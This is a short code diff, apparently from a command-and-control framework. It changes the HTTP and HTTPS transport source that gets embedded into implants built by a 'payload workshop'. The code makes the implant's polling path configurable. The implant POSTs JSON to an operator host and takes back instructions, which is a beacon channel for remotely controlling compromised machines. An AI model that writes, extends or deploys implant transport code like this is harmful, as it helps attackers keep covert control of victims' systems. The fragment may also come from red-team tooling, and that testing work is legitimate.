@@ -6,7 +6,8 @@ from .implant_transports import DNS_CLIENT_CORE, TLS_CLIENT_HELPER_SOURCE
 # protocol selected in the payload workshop is embedded initially.
 
 HTTP_SOURCE = r'''def _onboard_http(outer):
-    url = "http://%s:%s/poll" % (CONFIG["host"], int(CONFIG["port"]))
+    path = str(CONFIG.get("http_path") or "/poll")
+    url = "http://%s:%s%s" % (CONFIG["host"], int(CONFIG["port"]), path)
     request = urllib.request.Request(url, data=json.dumps(outer).encode("utf-8"), headers={"Content-Type": "application/json"}, method="POST")
     with urllib.request.urlopen(request, timeout=30) as response:
         return json.loads(response.read().decode("utf-8"))
@@ -15,7 +16,8 @@ _ONBOARD_TRANSPORTS["http"] = _onboard_http
 
 HTTPS_SOURCE = TLS_CLIENT_HELPER_SOURCE + r'''
 def _onboard_https(outer):
-    url = "https://%s:%s/poll" % (CONFIG["host"], int(CONFIG["port"]))
+    path = str(CONFIG.get("http_path") or "/poll")
+    url = "https://%s:%s%s" % (CONFIG["host"], int(CONFIG["port"]), path)
     request = urllib.request.Request(url, data=json.dumps(outer).encode("utf-8"), headers={"Content-Type": "application/json"}, method="POST")
     with _tls_urlopen(request, timeout=30) as response:
         return json.loads(response.read().decode("utf-8"))
